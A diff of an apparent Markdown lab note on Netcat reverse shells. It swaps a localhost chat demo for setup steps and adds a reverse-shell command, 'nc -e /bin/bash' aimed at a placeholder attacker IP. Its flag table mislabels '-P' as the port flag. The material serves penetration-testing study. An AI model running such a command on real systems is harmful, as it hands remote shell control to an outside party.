@@ -17,52 +17,68 @@ Unlike a bind shell, the target connects to the attacker's machine.
 └──────────────────┘       └──────────────────┘
 ```
 
-## ⚙️ Netcat basics
+![[reverse-shell-vs-bind-shell-image.png|336]]
+## 1. 📦 Installation
 
-**1. Start a listener**
-
-```bash
-nc -lv 4444
-```
-
-Listens for incoming TCP connections on port `4444`.
-
-**2. Connect from another terminal**
+> [!important] First, update your package repositories and install `nc-traditional`.
 
 ```bash
-nc 127.0.0.1 4444
+sudo apt update
+sudo apt install nc-traditional
 ```
 
-Connects to the listener running on localhost.
+## 2. ⚙️ Configuration
 
-**3. Test communication**
-
-Type a message in either terminal.
+Configure Netcat to use the traditional version:
 
 ```bash
-Hello from client!
+sudo update-alternatives --config nc
 ```
 
-The message appears in the other terminal.
+> [!warning] Select **traditional nc** from the available options.
 
-> [!important] 💡 This demonstrates the basic client-to-listener communication used by reverse connections.
+## 3. 🖥️ Lab Architecture
 
-## 🔍 Important concepts
+Before testing connectivity, understand your lab architecture:
 
-|Term|Meaning|
-|---|---|
-|Listener|Waits for incoming connections|
-|Client|Initiates the connection|
-|LHOST|Listening machine's IP|
-|LPORT|Listening port|
-|Shell|Command-line interface|
-|TCP|Connection-oriented protocol|
+- **Attacker machine:** Testing machine.
+- **Machine B:** Remote test machine.
+- **Network:** Ensure both machines can communicate.
+- **Firewall:** Check that the required traffic is permitted.
 
-## ⚠️ Remember
+## 4. 🔌 Connectivity Testing
 
-- Reverse shell: target connects back.
-- Bind shell: target listens for connections.
-- Firewalls and NAT can affect connectivity.
+> [!important] We use Netcat to initialize reverse shell connectivity between two machines.
+
+**Attacker machine — Listening:**
+
+```bash
+nc -lvnP <PORT> -s <attacker IP address>
+```
+
+> [!example] Flags explanation
+
+| Flag | Description |
+| ---- | ----------- |
+| `-l` | listening   |
+| `-v` | verbose     |
+| `-n` | IP only     |
+| `-P` | port        |
+
+**Machine B — Connecting:**
+
+```bash
+nc -e /bin/bash <attacker IP address> <port> 
+```
+
+> [!example] Flags explanation
+
+| Flag | Description  |
+| ---- | ------------ |
+| `-e` | shell expose |
+
+> [!success] If the connection is successful, you should be able to access machine B.
+
 ## 🎥 Video Reference
 
 ![](https://www.youtube.com/watch?v=bXCeFPNWjsM)
